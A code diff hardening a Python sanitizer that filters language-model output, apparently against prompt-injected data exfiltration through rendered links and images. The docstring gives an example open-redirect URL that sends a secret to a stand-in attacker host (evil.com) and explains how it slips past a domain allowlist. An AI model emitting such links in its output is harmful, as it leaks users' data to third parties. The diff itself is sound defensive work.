@@ -5,8 +5,10 @@ makes the user's browser exfiltrate data with no click. So model text is
 reduced to a tiny safe subset before it is shown:
   - images (markdown or HTML) are removed, always
   - HTML tags are removed
-  - markdown links survive only if their domain is allowlisted; otherwise the
-    link text stays and the URL is dropped
+  - markdown links survive only if their domain is allowlisted AND the URL
+    carries no embedded URL or userinfo (an allowlisted open redirect such as
+    https://acme.com/r?to=https://evil.com/?d=secret would still exfiltrate;
+    found by eval/adaptive.py); otherwise the link text stays, URL dropped
   - bare URLs to non-allowlisted domains are defanged (not clickable)
 """
 from __future__ import annotations
@@ -34,9 +36,18 @@ class SanitizeResult:
         return bool(self.removed)
 
 
+EMBEDDED_URL = re.compile(r"(?:https?|ftp)(?::|%3a)|//|%2f%2f|\\\\", re.I)
+
+
 def _allowed(url: str, allow: set[str]) -> bool:
     d = norm_domain(url)
-    return bool(d) and any(d == a or d.endswith("." + a) for a in allow)
+    if not d or not any(d == a or d.endswith("." + a) for a in allow):
+        return False
+    rest = re.sub(r"^\s*(?:https?:)?//", "", url, flags=re.I)
+    netloc, _, tail = rest.partition("/")
+    if "@" in netloc or "\\" in netloc:
+        return False  # userinfo / backslash tricks: the browser may go elsewhere
+    return not EMBEDDED_URL.search("/" + tail if tail else "")
 
 
 def sanitize_output(text: str, allow_domains: set[str]) -> SanitizeResult:
